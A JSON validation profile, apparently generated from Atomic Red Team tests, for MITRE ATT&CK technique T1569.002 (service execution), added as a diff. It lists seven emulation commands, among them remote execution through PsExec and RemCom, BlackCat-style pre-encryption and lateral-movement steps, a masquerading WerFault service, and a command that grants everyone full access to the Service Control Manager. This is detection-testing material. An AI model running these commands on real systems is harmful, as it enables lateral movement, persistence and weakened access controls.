@@ -1,0 +1,77 @@
+{
+  "profile_id": "profile_t1569_002",
+  "name": "T1569.002: System Services: Service Execution",
+  "tactical_phase": "Execution",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1569.002.",
+  "technique_ids": [
+    "T1569.002"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5,
+    6,
+    7
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1569.002",
+      "technique_name": "System Services: Service Execution",
+      "name": "Execute a Command as a Service",
+      "auto_generated_guid": "2382dee2-a75f-49aa-9378-f52df6ed3fb1",
+      "executor": "command_prompt",
+      "command": "sc.exe create #{service_name} binPath= \"#{executable_command}\"\nsc.exe start #{service_name}\nsc.exe delete #{service_name}\n"
+    },
+    {
+      "technique_id": "T1569.002",
+      "technique_name": "System Services: Service Execution",
+      "name": "Use PsExec to execute a command on a remote host",
+      "auto_generated_guid": "873106b7-cfed-454b-8680-fa9f6400431c",
+      "executor": "command_prompt",
+      "command": "\"PathToAtomicsFolder\\..\\ExternalPayloads\\PsExec.exe\" \\\\#{remote_host} -i -u #{user_name} -p #{password} -accepteula \"C:\\Windows\\System32\\calc.exe\"\n"
+    },
+    {
+      "technique_id": "T1569.002",
+      "technique_name": "System Services: Service Execution",
+      "name": "BlackCat pre-encryption cmds with Lateral Movement",
+      "auto_generated_guid": "31eb7828-97d7-4067-9c1e-c6feb85edc4b",
+      "executor": "powershell",
+      "command": "cmd.exe /c \"wmic \tcsproduct \tget UUID\" \ncmd.exe /c \"fsutil behavior \tset SymlinkEvaluation R2L:1\" \ncmd.exe /c \"fsutil behavior set \tSymlinkEvaluation R2R:1\"\nreg    add    HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\LanmanServer\\Parameters    /v MaxMpxCt /d 65535 /t REG_DWORD /f      \ncopy \"PathToAtomicsFolder\\..\\ExternalPayloads\\PsExec.exe\" $env:temp\ncmd.exe /c \"$env:temp\\psexec.exe  -accepteula  \\\\#{targethost} cmd.exe  /c echo \"--access-token\"\"\n"
+    },
+    {
+      "technique_id": "T1569.002",
+      "technique_name": "System Services: Service Execution",
+      "name": "Use RemCom to execute a command on a remote host",
+      "auto_generated_guid": "a5d8cdeb-be90-43a9-8b26-cc618deac1e0",
+      "executor": "command_prompt",
+      "command": "\"PathToAtomicsFolder\\..\\ExternalPayloads\\remcom.exe\" \\\\#{remote_host} /user:#{user_name} /pwd:#{password} cmd.exe\n"
+    },
+    {
+      "technique_id": "T1569.002",
+      "technique_name": "System Services: Service Execution",
+      "name": "Snake Malware Service Create",
+      "auto_generated_guid": "b8db787e-dbea-493c-96cb-9272296ddc49",
+      "executor": "command_prompt",
+      "command": "sc.exe create \"WerFaultSvc\" binPath= \"$env:windir\\WinSxS\\x86_microsoft-windows-errorreportingfaults_31bf3856ad364e35_4.0.9600.16384_none_a13f7e283339a050\\WerFault.exe\" DisplayName= \"WerFault Service\" start= auto\n"
+    },
+    {
+      "technique_id": "T1569.002",
+      "technique_name": "System Services: Service Execution",
+      "name": "Modifying ACL of Service Control Manager via SDET",
+      "auto_generated_guid": "bf07f520-3909-4ef5-aa22-877a50f2f77b",
+      "executor": "command_prompt",
+      "command": "sc.exe sdset scmanager D:(A;;KA;;;WD)\n"
+    },
+    {
+      "technique_id": "T1569.002",
+      "technique_name": "System Services: Service Execution",
+      "name": "Pipe Creation - PsExec Tool Execution From Suspicious Locations",
+      "auto_generated_guid": "004a5d68-627b-452d-af3d-43bd1fc75a3b",
+      "executor": "powershell",
+      "command": "cd C:\\Users\\Public\\Temp\\ \n.\\PsExec.exe -i -s cmd  -accepteula"
+    }
+  ]
+}
